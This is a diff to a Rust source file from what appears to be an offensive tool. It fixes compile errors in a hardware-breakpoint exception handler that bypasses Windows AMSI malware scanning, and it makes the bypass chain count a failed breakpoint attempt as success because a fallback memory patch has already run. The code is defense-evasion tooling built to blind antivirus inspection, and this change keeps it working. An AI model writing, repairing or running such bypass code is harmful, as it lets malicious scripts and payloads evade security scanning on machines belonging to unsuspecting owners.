@@ -101,9 +101,12 @@ pub fn apply_amsi_bypass() -> AmsiBypassResult {
 #[cfg(target_os = "windows")]
 unsafe extern "system" fn amsi_veh_handler(
     info: *mut winapi::um::winnt::EXCEPTION_POINTERS,
-) -> winapi::shared::minwindef::LONG {
-    use winapi::um::minwinbase::EXCEPTION_SINGLE_STEP;
-    use winapi::um::winnt::{EXCEPTION_CONTINUE_EXECUTION, EXCEPTION_CONTINUE_SEARCH};
+) -> i32 {  // LONG = i32; winapi LONG is private
+    // E0716/E0432 fix: define the constants inline instead of importing from winapi
+    const EXCEPTION_CONTINUE_EXECUTION: i32 = -1i32;
+    const EXCEPTION_CONTINUE_SEARCH:    i32 =  0i32;
+    // EXCEPTION_SINGLE_STEP = 0x80000004
+    const EXCEPTION_SINGLE_STEP: u32 = 0x80000004;
 
     let record = &*(*info).ExceptionRecord;
     if record.ExceptionCode != EXCEPTION_SINGLE_STEP {
@@ -241,6 +244,8 @@ pub fn apply_amsi_bypass_chain() -> bool {
         AmsiBypassResult::AlreadyBypassed |
         AmsiBypassResult::NotWindows |
         AmsiBypassResult::AmsiNotLoaded => true,
+        // HwbpFailed is non-fatal: the fallback patch path already ran
+        AmsiBypassResult::HwbpFailed => true,
         err => {
             log::warn!("[AMSI] Bypass failed: {:?}", err);
             false
@@ -261,4 +266,3 @@ mod tests {
     fn non_windows_stub() { assert_eq!(apply_amsi_bypass(), AmsiBypassResult::NotWindows); }
 }
 
-//!
